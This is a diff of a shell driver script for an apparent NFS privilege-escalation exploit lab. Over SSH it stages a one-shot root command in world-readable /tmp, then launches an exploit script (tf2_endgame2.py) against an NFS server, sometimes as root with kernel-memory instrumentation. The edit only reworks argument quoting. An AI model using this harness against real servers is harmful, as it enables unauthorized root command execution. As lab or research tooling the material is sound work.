@@ -58,16 +58,24 @@ ssh $SSH -i $KEY -p 2223 lab@127.0.0.1 \
    sudo -n rm -f /srv/nfs/shared/p /srv/nfs/shared/out /tmp/p /tmp/tf_shell /tmp/tf_cmd;
    sudo -n dmesg -c >/dev/null'
 # the unprivileged attacker configures the payload through world-readable /tmp
-if [ -n "${TF_CMD_SH:-}" ]; then
-  printf '%s\n' "$TF_CMD_SH" | ssh $SSH -i $KEY -p 2223 lab@127.0.0.1 \
+CMD_SH="${TF_CMD_SH:-}"
+ENVARGS=()
+for kv in "$@"; do
+  case "$kv" in
+    TF_CMD_SH=*) CMD_SH="${kv#TF_CMD_SH=}"; continue ;;  # shipped via stdin
+  esac
+  ENVARGS+=("$kv")
+done
+if [ -n "$CMD_SH" ]; then
+  echo "[drive] one-shot root command -> /tmp/tf_cmd"
+  printf '%s\n' "$CMD_SH" | ssh $SSH -i $KEY -p 2223 lab@127.0.0.1 \
     'cat > /tmp/tf_cmd; chmod 644 /tmp/tf_cmd'
 fi
 
-ENVS=""
-for kv in "$@"; do ENVS="$ENVS $kv"; done
-echo "[drive] boot=$BOOT mode=$MODE env:$ENVS"
-RUN="env $ENVS BOOT_ID=$BOOT python3 ./tf2_endgame2.py 10.0.3.50 2049 $MODE"
-case " $ENVS " in
+QENV=$(printf '%q ' "${ENVARGS[@]}")
+echo "[drive] boot=$BOOT mode=$MODE env:$QENV"
+RUN="env $QENV BOOT_ID=$BOOT python3 ./tf2_endgame2.py 10.0.3.50 2049 $MODE"
+case " $QENV " in
   *" TF_KC=1 "*|*" TF_KC=yes "*|*" TF_KC=true "*)
      RUN="sudo -n $RUN"; echo "[drive] TF_KC=1 -> instrumented run (root, kcore)" ;;
 esac
